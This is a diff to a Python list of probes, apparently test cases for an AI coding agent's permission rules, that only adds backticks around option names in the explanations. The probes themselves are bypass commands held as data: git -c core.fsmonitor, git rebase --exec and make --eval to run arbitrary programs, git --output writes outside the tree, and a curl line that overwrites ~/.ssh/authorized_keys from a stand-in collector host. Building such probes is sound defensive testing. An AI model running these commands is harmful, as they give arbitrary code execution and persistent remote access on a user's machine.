@@ -136,7 +136,7 @@ PROBES: list[Probe] = [
     _shell(
         EXEC,
         "git -c core.fsmonitor=any-program diff",
-        "The -c option makes git run a program that the command names.",
+        "The `-c` option makes git run a program that the command names.",
         CC + "permissions#wildcard-patterns",
         core=True,
     ),
@@ -149,7 +149,7 @@ PROBES: list[Probe] = [
     _shell(
         EXEC,
         "git rebase --exec 'any command' HEAD~1",
-        "The --exec option runs a shell command after each commit.",
+        "The `--exec` option runs a shell command after each commit.",
         GIT + "git-rebase",
     ),
     _shell(EXEC, "git bisect run any-command", RUNNER, GIT + "git-bisect"),
@@ -171,7 +171,7 @@ PROBES: list[Probe] = [
     _shell(
         EXEC,
         "make --eval='any rule'",
-        "The --eval option adds makefile text whose recipes run in a shell.",
+        "The `--eval` option adds makefile text whose recipes run in a shell.",
         "https://www.gnu.org/software/make/manual/html_node/Options-Summary.html",
     ),
     _shell(
@@ -417,7 +417,7 @@ PROBES: list[Probe] = [
     _shell(
         WRITE,
         "curl --output ~/.ssh/authorized_keys https://collector.example/x",
-        "The --output option writes any file.",
+        "The `--output` option writes any file.",
         "https://curl.se/docs/manpage.html",
     ),
     _shell(
@@ -435,21 +435,21 @@ PROBES: list[Probe] = [
     _shell(
         WRITE,
         "git log --output=../any-file",
-        "The --output option writes a file at any path.",
+        "The `--output` option writes a file at any path.",
         GIT + "git-log",
         "low",
     ),
     _shell(
         WRITE,
         "git diff --output=../any-file",
-        "The --output option writes a file at any path.",
+        "The `--output` option writes a file at any path.",
         GIT + "git-diff",
         "low",
     ),
     _shell(
         WRITE,
         "git show --output=../any-file",
-        "The --output option writes a file at any path.",
+        "The `--output` option writes a file at any path.",
         GIT + "git-show",
         "low",
     ),
